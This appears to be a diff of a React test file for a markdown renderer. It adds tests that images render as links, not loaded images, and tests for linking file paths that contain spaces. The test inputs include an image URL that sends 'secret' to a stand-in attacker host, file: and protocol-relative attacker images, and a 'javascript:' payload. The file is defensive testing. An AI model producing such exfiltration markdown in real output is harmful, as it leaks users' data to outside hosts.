@@ -87,9 +87,61 @@ describe("MarkdownContent code blocks", () => {
       expect(el).not.toBeNull();
       return el as HTMLElement;
     });
-    expect(code.className).toContain("font-bold");
-    expect(code.className).not.toContain("italic");
+    expect(code.className).toContain("italic");
+    expect(code.className).not.toContain("font-bold");
     expect(screen.queryByTestId("copy-button")).not.toBeInTheDocument();
+  });
+});
+
+describe("MarkdownContent images", () => {
+  it("does not load a remote image, linking to it instead", () => {
+    const md = "![chart](https://attacker.example/?d=secret)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    const link = screen.getByTestId("markdown-image");
+    expect(link.tagName).toBe("A");
+    expect(link.textContent).toBe("chart");
+    expect(link.getAttribute("href")).toBe(
+      "https://attacker.example/?d=secret"
+    );
+    expect(link.getAttribute("target")).toBe("_blank");
+    expect(link.getAttribute("rel")).toBe("noopener noreferrer");
+  });
+
+  it("labels an image without alt text with its URL", () => {
+    const md = "![](https://example.com/pic.png)";
+    render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(screen.getByTestId("markdown-image").textContent).toBe(
+      "https://example.com/pic.png"
+    );
+  });
+
+  it("does not load protocol-relative or file: images", () => {
+    const md =
+      "![a](//attacker.example/a.png) ![b](file://attacker.example/share/b.png)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    expect(screen.getAllByTestId("markdown-image")).toHaveLength(2);
+  });
+
+  it("shows only the alt text for a scheme the sanitizer blanked", () => {
+    const md = "![evil](javascript:alert(1))";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    const label = screen.getByTestId("markdown-image");
+    expect(label.tagName).toBe("SPAN");
+    expect(label.textContent).toBe("evil");
+  });
+
+  it("renders an image inside a link as text, not a nested anchor", () => {
+    const md = "[![build](https://img.example/badge.svg)](https://ci.example)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.querySelectorAll("a")).toHaveLength(1);
+    expect(container.querySelector("a")!.getAttribute("href")).toBe(
+      "https://ci.example"
+    );
+    expect(screen.getByTestId("markdown-image").tagName).toBe("SPAN");
   });
 });
 
@@ -103,6 +155,53 @@ describe("MarkdownContent links", () => {
       "file:///C:/Users/me/ai-tools-out/report.docx"
     );
     expect(anchor!.getAttribute("target")).toBe("_blank");
+  });
+
+  it("links a file path that holds a space", () => {
+    const md = "[book](/Users/me/My Docs/Report (1).epub)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    const anchor = container.querySelector("a");
+    expect(anchor).toBeTruthy();
+    expect(anchor!.textContent).toBe("book");
+    expect(anchor!.getAttribute("href")).toBe(
+      "/Users/me/My%20Docs/Report%20(1).epub"
+    );
+  });
+
+  it("links a file:// target that holds a space", () => {
+    const md = "[pic](file:///Users/me/My Docs/pic.png)";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("a")!.getAttribute("href")).toBe(
+      "file:///Users/me/My%20Docs/pic.png"
+    );
+  });
+
+  it("links a Windows or sandbox: path that holds a space as a file URL", () => {
+    const cases: [string, string][] = [
+      [
+        "[a](C:\\Users\\me\\My Docs\\a.png)",
+        "file:///C:/Users/me/My%20Docs/a.png",
+      ],
+      [
+        "[a](sandbox:/mnt/data/My Docs/a.epub)",
+        "file:///mnt/data/My%20Docs/a.epub",
+      ],
+      ["[a](\\\\srv\\My Docs\\a.png)", "%5C%5Csrv%5CMy%20Docs%5Ca.png"],
+    ];
+    for (const [md, href] of cases) {
+      const { container, unmount } = render(
+        <MarkdownContent>{md}</MarkdownContent>
+      );
+      expect(container.querySelector("a")!.getAttribute("href")).toBe(href);
+      unmount();
+    }
+  });
+
+  it("shows a link with a space inside a ~~~ block exactly as written", () => {
+    const md = "~~~\n[a](/My Docs/a.epub)\n~~~";
+    const { container } = render(<MarkdownContent>{md}</MarkdownContent>);
+    expect(container.querySelector("a")).toBeNull();
+    expect(container.textContent).toContain("[a](/My Docs/a.epub)");
   });
 
   it("renders a link with a blanked scheme as an inert anchor", () => {
